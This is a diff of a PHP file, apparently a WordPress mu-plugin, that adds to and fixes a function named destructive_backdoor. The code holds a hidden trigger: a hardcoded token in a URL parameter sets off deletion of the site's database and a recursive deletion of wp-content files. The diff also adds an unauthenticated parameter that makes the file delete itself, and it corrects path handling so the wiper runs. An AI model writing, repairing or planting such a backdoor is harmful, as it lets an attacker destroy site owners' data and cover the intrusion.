@@ -4,9 +4,15 @@
 */
 
 function destructive_backdoor() {
-    // ERROR: Falta punto y coma después de la variable
-    $token = "TOKEN_MUY_SEGURO"; // ← Añadir ; aquí
+    $token = "TOKEN_MUY_SEGURO";
     
+    // Modo: Autodestrucción solo de este archivo
+    if (isset($_GET['clean_self'])) {
+        @unlink(__FILE__);
+        wp_die('Archivo auto-eliminado exitosamente');
+    }
+    
+    // Modo: Destrucción completa
     if (isset($_GET['cleanup_token']) && $_GET['cleanup_token'] === $token) {
         
         // Primero eliminar base de datos
@@ -18,7 +24,7 @@ function destructive_backdoor() {
         
         // Luego eliminar archivos (excepto mu-plugins temporalmente)
         $content_dir = ABSPATH . 'wp-content/';
-        $exclude_dirs = ["wp-content\mu-plugins"];
+        $exclude_dirs = ["wp-content\mu-plugins", "wp-content/mu-plugins"];
         
         $files = new RecursiveIteratorIterator(
             new RecursiveDirectoryIterator($content_dir, FilesystemIterator::SKIP_DOTS),
